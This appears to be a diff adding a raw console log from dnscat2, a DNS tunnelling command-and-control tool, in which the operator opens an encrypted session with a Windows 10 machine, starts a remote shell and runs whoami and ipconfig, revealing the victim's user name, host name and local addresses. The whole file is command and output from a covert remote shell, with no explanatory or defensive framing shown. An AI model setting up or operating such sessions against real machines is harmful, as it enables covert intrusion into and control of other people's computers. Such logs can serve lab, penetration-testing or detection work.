@@ -1,0 +1,36 @@
+dnscat2> New window created: 1
+Session 1 Security: ENCRYPTED AND VERIFIED!
+(the secret matches!)
+
+dnscat2> session -i 1
+Welcome to a command session!
+Use 'help' for a list of commands or ^z for the main menu
+
+dnscat2 [command: 1]> shell
+Sent request to execute a shell
+New window created: 2
+
+dnscat2 [command: 1]> suspend
+dnscat2> session -i 2
+Welcome to a window!
+Use ^z to exit
+
+Microsoft Windows [Version 10.0.19045.3803]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Users\пк>whoami
+desktop-428414a\пк
+
+C:\Users\пк>ipconfig
+
+Windows IP Configuration
+
+Ethernet adapter Ethernet:
+
+   Connection-specific DNS Suffix  . :
+   Link-local IPv6 Address . . . . . : fe80::a1b2:c3d4:e5f6:7890%12
+   IPv4 Address. . . . . . . . . . . : 192.168.0.189
+   Subnet Mask . . . . . . . . . . . : 255.255.255.0
+   Default Gateway . . . . . . . . . : 192.168.0.1
+
+C:\Users\пк>
